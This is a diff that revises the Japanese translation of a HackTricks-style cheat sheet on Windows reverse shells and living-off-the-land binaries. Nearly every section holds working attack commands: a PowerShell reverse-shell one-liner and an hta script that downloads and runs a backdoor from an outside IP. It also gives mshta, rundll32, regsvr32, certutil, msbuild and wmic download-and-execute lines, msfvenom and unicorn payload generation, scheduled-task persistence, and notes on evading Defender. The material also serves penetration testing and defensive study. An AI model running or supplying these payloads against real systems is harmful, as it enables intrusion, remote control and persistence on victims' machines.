@@ -1,13 +1,13 @@
-# Shells - Windows
+# <span class="translation-source-anchor" id="shells---windows"></span>シェル - Windows
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## Lolbas
 
-[lolbas-project.github.io](https://lolbas-project.github.io/) は Windows 向けのもので、Linux 向けの [https://gtfobins.github.io/](https://gtfobins.github.io/) に相当します。<sup>[[13]](#references)[[14]](#references)</sup>
-Windows はプロセスのセキュリティにアクセス トークンと特権を使用し、Windows 11 にはオプションの `sudo` コマンドも含まれています。<sup>[[11]](#references)[[12]](#references)</sup> 一部の **バイナリ** をどのように悪用して、**任意のコードを実行する** といった予期しない操作を行えるかを知っておくと役立ちます。<sup>[[13]](#references)</sup>
+[lolbas-project.github.io](https://lolbas-project.github.io/) は Windows 向けのページであり、[https://gtfobins.github.io/](https://gtfobins.github.io/) が Linux 向けであるのと同様です。<sup>[[13]](#references)[[14]](#references)</sup>
+Windows はプロセスのセキュリティにアクセストークンと特権を使用します。また、Windows 11 にはオプションの `sudo` コマンドもあります。<sup>[[11]](#references)[[12]](#references)</sup> 一部の **バイナリ** を **どのように**（悪用も含めて）利用すれば、**任意のコードを実行する** といった想定外の動作を行えるのかを知っておくと役立ちます。<sup>[[13]](#references)</sup>
 
-以下にまとめた Windows の基本的な reverse-shell payloads は、HighOn.Coffee と PayloadsAllTheThings のチートシートにも記載されています。対象に合わせてパスとインストール済みのインタープリターを調整してください。<sup>[[1]](#references)[[4]](#references)</sup>
+以下にまとめた基本的な Windows リバースシェルのペイロードは、HighOn.Coffee と PayloadsAllTheThings のチートシートにも記載されています。パスとインストール済みのインタープリターは、対象に合わせて調整してください。<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## NC
 
@@ -35,7 +35,7 @@ ncat -l <PORT eg.443> --ssl
 
 ## SBD
 
-**[sbd](https://www.kali.org/tools/sbd/) は、移植性と安全性に優れた Netcat の代替ツールです**。Unix系システムと Win32 で動作します。強力な暗号化、プログラム実行、送信元ポートのカスタマイズ、継続的な再接続などの機能を備え、TCP/IP 通信に幅広く活用できます。Windows ユーザーは、Kali Linux ディストリビューションの sbd.exe を Netcat の信頼できる代替ツールとして使用できます。<sup>[[15]](#references)</sup>
+**[sbd](https://www.kali.org/tools/sbd/) は、移植性と安全性を備えた Netcat の代替ツールです**。Unix 系システムと Win32 で動作します。強力な暗号化、プログラムの実行、送信元ポートのカスタマイズ、継続的な再接続といった機能を備え、sbd は TCP/IP 通信に幅広く対応します。Windows ユーザーは、Kali Linux ディストリビューションに含まれる sbd.exe を、Netcat の信頼できる代替として使用できます。<sup>[[15]](#references)</sup>
 
 ```bash
 # Victims machine
@@ -78,7 +78,7 @@ lua5.1 -e 'local host, port = "127.0.0.1", 4444 local socket = require("socket")
 
 ## OpenSSH
 
-攻撃者 (Kali)
+攻撃者（Kali）
 
 ```bash
 openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes #Generate certificate
@@ -105,15 +105,15 @@ Start-Process -NoNewWindow powershell "IEX(New-Object Net.WebClient).downloadStr
 echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.13:8000/PowerUp.ps1') | powershell -noprofile
 ```
 
-ネットワーク呼び出しを実行するプロセス: **powershell.exe**\
-ディスクに書き込まれる Payload: **NO** (_少なくとも、procmon を使って確認した限りでは見つかりませんでした！_).<sup>[[5]](#references)</sup>
+ネットワーク通信を行うプロセス: **powershell.exe**\
+ディスクに書き込まれるペイロード: **なし**（_少なくとも procmon を使って確認できた範囲では、どこにもありませんでした！_）。<sup>[[5]](#references)</sup>
 
 ```bash
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
-ネットワーク呼び出しを実行するプロセス: **svchost.exe**\
-ディスクに書き込まれるペイロード: **WebDAV client local cache**.<sup>[[5]](#references)</sup>
+ネットワーク通信を行うプロセス: **svchost.exe**\
+ディスクに書き込まれるペイロード: **WebDAV クライアントのローカルキャッシュ**。<sup>[[5]](#references)</sup>
 
 **ワンライナー:**
 
@@ -121,7 +121,7 @@ powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
-**このドキュメントの末尾で、さまざまなPowershell Shellsについて詳しく確認してください**
+**この文書の末尾で、さまざまな PowerShell シェルについて詳しく確認できます**
 
 ## Mshta
 
@@ -139,17 +139,17 @@ mshta http://webserver/payload.hta
 mshta \\webdavserver\folder\payload.hta
 ```
 
-#### **hta-psh reverse shellの例（htaを使ってPS backdoorをダウンロードして実行）**
+#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**hta-psh リバースシェルの例（hta を使用して PS バックドアをダウンロードして実行）**
 
 ```xml
  <scRipt language="VBscRipT">CreateObject("WscrIpt.SheLL").Run "powershell -ep bypass -w hidden IEX (New-ObjEct System.Net.Webclient).DownloadString('http://119.91.129.12:8080/1.ps1')"</scRipt>
 ```
 
-**stager htaを使えば、Koadic zombieを簡単にダウンロードして実行できます**。<sup>[[3]](#references)</sup>
+**stager hta を使えば、Koadic zombie を非常に簡単にダウンロードして実行できます**。<sup>[[3]](#references)</sup>
 
-#### htaの例
+#### <span class="translation-source-anchor" id="hta-example"></span>hta の例
 
-[**こちらから**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)。<sup>[[7]](#references)</sup>
+[**こちらから**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
 
 ```xml
 <html>
@@ -168,7 +168,7 @@ mshta \\webdavserver\folder\payload.hta
 
 #### **mshta - sct**
 
-[**こちら**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
+[**こちらから**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
 
 ```xml
 <?XML version="1.0"?>
@@ -199,11 +199,11 @@ msf exploit(windows/misc/hta_server) > exploit
 Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given in the output of metasploit
 ```
 
-**Defender に検出される**
+**防御側によって検出**
 
 ## **Rundll32**
 
-[**DLL の Hello World の例**](https://github.com/carterjones/hello-world-dll)
+[**Dll の Hello World の例**](https://github.com/carterjones/hello-world-dll)
 
 - [こちらから](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
@@ -215,11 +215,11 @@ rundll32 \\webdavserver\folder\payload.dll,entrypoint
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication";o=GetObject("script:http://webserver/payload.sct");window.close();
 ```
 
-**Defender による検出**
+**防御側に検出される**
 
 **Rundll32 - sct**
 
-[mshta - sct](#mshta-sct) セクションに示されている scriptlet を再利用します。先頭のコメントに、対応する `rundll32.exe` ランチャーが記載されています。<sup>[[8]](#references)</sup>
+[mshta - sct](#mshta-sct) のセクションに示されたスクリプトレットを再利用してください。その冒頭のコメントには、対応する `rundll32.exe` ランチャーが含まれています。<sup>[[8]](#references)</sup>
 
 #### **Rundll32 - Metasploit**
 
@@ -242,7 +242,7 @@ rundll32.exe javascript:"\..\mshtml, RunHTMLApplication ";x=new%20ActiveXObject(
 
 ## Regsvr32
 
-- [こちら](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)。<sup>[[5]](#references)</sup>
+- [こちらから](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
@@ -252,14 +252,14 @@ regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
 regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 ```
 
-**Defenderによる検出**
+**防御側によって検知**
 
-#### Regsvr32 – /i引数を使った任意のDLL export（gatekeepingとpersistence）
+#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – /i 引数を使用した任意の DLL エクスポート（実行条件の制御と永続化）
 
-リモートのscriptlet（`scrobj.dll`）を読み込むだけでなく、`regsvr32.exe`はローカルのDLLを読み込み、その`DllRegisterServer`/`DllUnregisterServer` exportsを呼び出します。カスタムloaderは、署名済みのLOLBinに紛れ込ませながら任意のコードを実行するために、これを悪用することがよくあります。実際に確認されたtradecraftの例を2つ紹介します。<sup>[[6]](#references)</sup>
+リモートのスクリプトレットの読みみ込み（`scrobj.dll`）に加え、`regsvr32.exe` はローカルの DLL を読み込み、その `DllRegisterServer`/`DllUnregisterServer` エクスポートを呼び出します。カスタムローダーは、署名済みの LOLBin に紛れて任意のコードを実行するために、これを頻繁に悪用します。実際の攻撃で見られた手法には、次の2点があります:<sup>[[6]](#references)</sup>
 
-- Gatekeeping引数: `/i:<arg>`経由で特定のスイッチが渡されない限り、DLLは終了します。例: Chromiumのrenderer childを装う`/i:--type=renderer`。これにより、意図しない実行を防ぎ、sandboxを欺きやすくなります。
-- Persistence: 必要な`/i`引数を付けて、サイレントかつ高い権限でDLLを実行するように`regsvr32`をスケジュールし、updater taskを装います。
+- 実行条件を制御する引数: `/i:<arg>` を介して特定のスイッチが渡されない限り、DLL は終了します。たとえば `/i:--type=renderer` を使用して、Chromium のレンダラープロセスの子プロセスを装います。これにより、意図しない実行を減らし、サンドボックスによる解析を妨げます。
+- 永続化: アップデーターのタスクを装い、`regsvr32` が DLL をサイレントモード、高い権限、必須の `/i` 引数を指定して実行するようスケジュールします:
   ```powershell
   Register-ScheduledTask \
     -Action (New-ScheduledTaskAction -Execute "regsvr32" -Argument "/s /i:--type=renderer \"%APPDATA%\Microsoft\SystemCertificates\<name>.dll\"") \
@@ -270,13 +270,13 @@ regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
     -RunLevel Highest
   ```
 
-こちらも参照: JS loaderをステージングし、後から`regsvr32`で永続化するClickFixのclipboard-to-PowerShell variant。<sup>[[6]](#references)</sup>
+関連項目: JS ローダーをステージングし、後に `regsvr32` で永続化する ClickFix のクリップボードから PowerShell への亜種。<sup>[[6]](#references)</sup>
 {{#ref}}
 ../../generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.md
 {{#endref}}
 
 
-[**こちらから**](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1).<sup>[[9]](#references)</sup>
+[**ここから**](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1).<sup>[[9]](#references)</sup>
 
 ```html
 <?XML version="1.0"?>
@@ -310,7 +310,7 @@ run
 
 ## Certutil
 
-- [こちら](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)。<sup>[[5]](#references)</sup>
+- [こちらから](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 B64dll をダウンロードし、デコードして実行します。<sup>[[5]](#references)</sup>
 
@@ -324,7 +324,7 @@ B64exeをダウンロードし、デコードして実行します。<sup>[[5]](
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.exe & payload.exe
 ```
 
-**Defender によって検出**
+**Defender によって検出される**
 
 ## **Cscript/Wscript**
 
@@ -338,7 +338,7 @@ powershell.exe -c "(New-Object System.NET.WebClient).DownloadFile('http://10.2.0
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > shell.vbs
 ```
 
-**Defenderによって検出**
+**Defender により検出**
 
 ## PS-Bat
 
@@ -347,7 +347,7 @@ msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > sh
 ```
 
 ネットワーク呼び出しを実行するプロセス: **svchost.exe**\
-ディスクに書き込まれるペイロード: **WebDAV client local cache**。<sup>[[5]](#references)</sup>
+ディスク上に書き込まれるペイロード: **WebDAV クライアントのローカルキャッシュ**。<sup>[[5]](#references)</sup>
 
 ```bash
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 > shell.bat
@@ -358,7 +358,7 @@ impacket-smbserver -smb2support kali `pwd`
 \\10.8.0.3\kali\shell.bat
 ```
 
-**Defenderによって検出**
+**防御側によって検出される**
 
 ## **MSIExec**
 
@@ -369,13 +369,13 @@ msfvenom -p windows/meterpreter/reverse_tcp lhost=10.2.0.5 lport=1234 -f msi > s
 python -m SimpleHTTPServer 80
 ```
 
-被害者：
+被害者:
 
 ```
 victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
 ```
 
-**検出**
+**検出済み**
 
 ## **Wmic**
 
@@ -385,7 +385,7 @@ victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
 wmic os get /format:"https://webserver/payload.xsl"
 ```
 
-xslファイルの例 [はこちら](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)。<sup>[[10]](#references)</sup>
+xsl ファイルの例 [こちらから](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7).<sup>[[10]](#references)</sup>
 
 ```xml
 <?xml version='1.0'?>
@@ -399,102 +399,102 @@ xslファイルの例 [はこちら](https://gist.github.com/Arno0x/fa7eb036f6f4
 </stylesheet>
 ```
 
-**検出されない**
+**検出されません**
 
-**stager wmicを使えば、Koadic zombieを非常に簡単にダウンロードして実行できます**。<sup>[[3]](#references)</sup>
+**stager wmic を使えば、Koadic zombie を非常に簡単にダウンロードして実行できます**.<sup>[[3]](#references)</sup>
 
 ## Msbuild
 
-- [こちら](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)。<sup>[[5]](#references)</sup>
+- [こちらから](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```
 cmd /V /c "set MB="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe" & !MB! /noautoresponse /preprocess \\webdavserver\folder\payload.xml > payload.xml & !MB! payload.xml"
 ```
 
-このプロジェクトでは、アプリケーションのホワイトリストや `powershell.exe` の制限を回避し、PowerShell風の shell を提供する PowerShell host として MSBuildShell を紹介しています。<sup>[[16]](#references)</sup>\
-これをダウンロードして実行するだけです: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj)。<sup>[[16]](#references)</sup>
+このプロジェクトでは、MSBuildShell を、アプリケーションのホワイトリスト化と `powershell.exe` の制限を回避し、PowerShell のようなシェルを提供できる PowerShell ホストとして紹介しています。<sup>[[16]](#references)</sup>\
+これをダウンロードして実行するだけです: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj).<sup>[[16]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 ```
 
-**検知されない**
+**検出されない**
 
-悪意のある C# プロジェクトは、誰かが明示的に `MSBuild.exe` を実行したり、プロジェクトをビルドしたりする前に、[Visual Studio で開いたときに MSBuild のデザイン時ターゲットを実行する](../../windows-hardening/visual-studio-project-msbuild-execution.md)こともできます。<sup>[[28]](#references)</sup>
+悪意のある C# プロジェクトは、[Visual Studio で開かれたときに MSBuild のデザインタイムターゲットを実行することもあります](../../desktop-application-security/visual-studio-project-msbuild-execution.md)。これは、誰かが明示的に `MSBuild.exe` を呼び出したり、プロジェクトをビルドしたりする前に起こります。<sup>[[28]](#references)</sup>
 
 ## **CSC**
 
-被害者のマシンで C# コードをコンパイルします。<sup>[[17]](#references)[[18]](#references)</sup>
+被害者のマシン上で C# コードをコンパイルします。<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /unsafe /out:shell.exe shell.cs
 ```
 
-C# reverse shellの基本的なものは、こちらからダウンロードできます: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
+基本的な C# リバースシェルは、こちらからダウンロードできます: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
 
 **検出されない**
 
 ## **Regasm/Regsvc**
 
-- [こちら](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [こちらから](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /u \\webdavserver\folder\payload.dll
 ```
 
-**試したことはありません**
+**試していません**
 
 [**https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182**](https://gist.github.com/Arno0x/71ea3afb412ec1a5490c657e58449182).<sup>[[2]](#references)</sup>
 
 ## Odbcconf
 
-- [こちら](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)。<sup>[[5]](#references)</sup>
+- [こちらから](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 ```
 
-**試したことはありません**
+**まだ試していません**
 
 [**https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2**](https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2).<sup>[[2]](#references)</sup>
 
-## Powershell Shells
+## <span class="translation-source-anchor" id="powershell-shells"></span>PowerShell シェル
 
 ### PS-Nishang
 
 [https://github.com/samratashok/nishang](https://github.com/samratashok/nishang)
 
-**Shells** フォルダには、さまざまな shell が多数あります。Invoke-_PowerShellTcp.ps1_ をダウンロードして実行するには、スクリプトのコピーを作成し、ファイルの末尾に以下を追加します:<sup>[[19]](#references)</sup>
+**Shells** フォルダーには、さまざまなシェルが多数あります。Invoke-_PowerShellTcp.ps1_ をダウンロードして実行するには、スクリプトのコピーを作成し、ファイルの末尾に次の内容を追加します:<sup>[[19]](#references)</sup>
 
 ```
 Invoke-PowerShellTcp -Reverse -IPAddress 10.2.0.5 -Port 4444
 ```
 
-Webサーバーでスクリプトを配信し、被害者側で実行します:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
+Webサーバーでスクリプトの配信を開始し、被害者側で実行します:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
 ```
 
-Defender は（まだ、2019/04/03 時点で）これを悪意のあるコードとして検出しません。
+Defender は（2019年3月4日時点ではまだ）悪意のあるコードとして検出しません。
 
-**TODO: 他の nishang shells を確認**
+**TODO: 他の nishang シェルを確認する**
 
 ### **PS-Powercat**
 
 [**https://github.com/besimorhino/powercat**](https://github.com/besimorhino/powercat)
 
-ダウンロードして、web server を起動し、listener を起動してから、被害者側で実行します。<sup>[[22]](#references)</sup>
+ダウンロードし、Web サーバーを起動し、リスナーを起動して、被害者側で実行します。<sup>[[22]](#references)</sup>
 
 ```
  powershell -exec bypass -c "iwr('http://10.2.0.5/powercat.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-Defenderは（2019年3月4日時点では）これを悪意のあるコードとして検出しません。
+Defender はこれを悪意のあるコードとして検出しません（今のところ、3/04/2019）。
 
-**powercatが提供するその他のオプション:**
+**powercat が提供するその他のオプション：**
 
-Bind shells、Reverse shell（TCP、UDP、DNS）、Port redirect、upload/download、Generate payloads、Serve files...<sup>[[22]](#references)</sup>
+Bind shell、Reverse shell（TCP、UDP、DNS）、ポートリダイレクト、アップロード／ダウンロード、ペイロードの生成、ファイルの提供...<sup>[[22]](#references)</sup>
 
 ```
 Serve a cmd Shell:
@@ -517,31 +517,31 @@ Start A Persistent Server That Serves a File:
 
 [https://github.com/EmpireProject/Empire](https://github.com/EmpireProject/Empire)
 
-PowerShellランチャーを作成し、ファイルに保存して、ダウンロードして実行します。<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
+PowerShell ランチャーを作成し、ファイルに保存してから、ダウンロードして実行します。<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
 ```
 
-**悪意のあるコードとして検出**
+**悪意のあるコードとして検出される**
 
 ### MSF-Unicorn
 
 [https://github.com/trustedsec/unicorn](https://github.com/trustedsec/unicorn)
 
-unicornを使用して、metasploit backdoorのpowershell版を作成します。<sup>[[24]](#references)</sup>
+unicorn を使用して、Metasploit のバックドアの PowerShell 版を作成します。<sup>[[24]](#references)</sup>
 
 ```
 python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
 ```
 
-作成したリソースで msfconsole を起動します:<sup>[[24]](#references)</sup>
+作成したリソースを指定して msfconsole を起動します:<sup>[[24]](#references)</sup>
 
 ```
 msfconsole -r unicorn.rc
 ```
 
-_powershell_attack.txt_ ファイルを配信するWebサーバーを起動し、被害者側で以下を実行します:<sup>[[24]](#references)</sup>
+_powershell_attack.txt_ ファイルを配信する Web サーバーを起動し、被害者の環境で実行します。<sup>[[24]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
@@ -549,41 +549,41 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 
 **悪意のあるコードとして検出**
 
-## その他
+## <span class="translation-source-anchor" id="more"></span>その他
 
-[PS>Attack](https://github.com/jaredhaight/PSAttack) いくつかの攻撃用PSモジュールが事前に読み込まれたPSコンソール（暗号化済み）\
+[PS>Attack](https://github.com/jaredhaight/PSAttack) 攻撃用のPSモジュールをいくつか事前に読み込んだPSコンソール（暗号化済み）\
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
-[WinPWN](https://github.com/SecureThisShit/WinPwn) いくつかの攻撃用PSモジュールとproxy detectionを備えたPSコンソール（IEX）。<sup>[[25]](#references)</sup>
+WinPWN](https://github.com/SecureThisShit/WinPwn) 攻撃用のPSモジュールとプロキシ検出機能を備えたPSコンソール（IEX）。<sup>[[25]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [Reverse Shell Cheat Sheet: PHP、ASP、Netcat、Bash、Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Arno0xのGitHub Gists](https://gist.github.com/Arno0x)
-- [3] [Koadic – COM Command & Control Framework](https://www.hackingarticles.in/koadic-com-command-control-framework/)
-- [4] [Reverse Shell Cheatsheet - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [リモートPayloadをダウンロードして任意のコードを実行するWindows One-liner](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
-- [6] [Check Point Research – 純粋なカーテンの裏側：RATからBuilder、そしてCoderへ](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [7] [calc.hta – HTA reverse executionの例（Arno0x gist）](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
-- [8] [scriptlet.sct – mshta/rundll32 scriptletの例（Arno0x gist）](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
-- [9] [regsvr32.sct – Regsvr32 scriptletの例（Arno0x gist）](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
-- [10] [wmic.xsl – WMIC XSL stylesheetの例（Arno0x gist）](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
-- [11] [Access Tokens – Win32 apps（Microsoft Learn）](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
+- [1] [リバースシェルのチートシート：PHP、ASP、Netcat、Bash、Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Arno0xのGitHub Gist](https://gist.github.com/Arno0x)
+- [3] [Koadic – COMコマンド＆コントロールフレームワーク](https://www.hackingarticles.in/koadic-com-command-control-framework/)
+- [4] [リバースシェルのチートシート - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [リモートペイロードをダウンロードして任意のコードを実行するWindowsのワンライナー](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)
+- [6] [Check Point Research – 純粋なカーテンの下で：RATからビルダー、コーダーへ](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [7] [calc.hta – HTAを使ったリバース実行の例（Arno0xのgist）](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)
+- [8] [scriptlet.sct – mshta/rundll32のスクリプトレットの例（Arno0xのgist）](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)
+- [9] [regsvr32.sct – Regsvr32のスクリプトレットの例（Arno0xのgist）](https://gist.github.com/Arno0x/81a8b43ac386edb7b437fe1408b15da1)
+- [10] [wmic.xsl – WMICのXSLスタイルシートの例（Arno0xのgist）](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)
+- [11] [アクセストークン – Win32アプリ（Microsoft Learn）](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-tokens)
 - [12] [Windows用Sudo（Microsoft Learn）](https://learn.microsoft.com/en-us/windows/advanced-settings/sudo/)
 - [13] [LOLBAS](https://lolbas-project.github.io/)
 - [14] [GTFOBins](https://gtfobins.github.io/)
-- [15] [sbd | Kali Linux Tools](https://www.kali.org/tools/sbd/)
+- [15] [sbd | Kali Linuxツール](https://www.kali.org/tools/sbd/)
 - [16] [MSBuildShell](https://github.com/Cn33liz/MSBuildShell)
-- [17] [Compiler Options – 言語機能ルール（Microsoft Learn）](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
-- [18] [Compiler Options – 出力オプション（Microsoft Learn）](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
+- [17] [コンパイラオプション – 言語機能の規則（Microsoft Learn）](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
+- [18] [コンパイラオプション – 出力オプション（Microsoft Learn）](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
 - [19] [Nishang](https://github.com/samratashok/nishang)
 - [20] [Invoke-WebRequest（Microsoft Learn）](https://learn.microsoft.com/en-us/powershell/module/Microsoft.PowerShell.Utility/Invoke-WebRequest?view=powershell-5.1)
 - [21] [Invoke-Expression（Microsoft Learn）](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-expression?view=powershell-7.5)
 - [22] [powercat](https://github.com/besimorhino/powercat)
-- [23] [Empire（アーカイブ済みリポジトリ）](https://github.com/EmpireProject/Empire)
+- [23] [Empire（アーカイブされたリポジトリ）](https://github.com/EmpireProject/Empire)
 - [24] [Unicorn](https://github.com/trustedsec/unicorn)
 - [25] [WinPwn](https://github.com/SecureThisShit/WinPwn)
 - [26] [Empire Wiki](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Empire Wiki](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
-- [28] [Unit 42 - Blinder Tunnelキャンペーン、イラクのインフラを標的に](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [28] [Unit 42 - Blinder Tunnelキャンペーンがイラクのインフラを標的に](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
 
 {{#include ../../banners/hacktricks-training.md}}
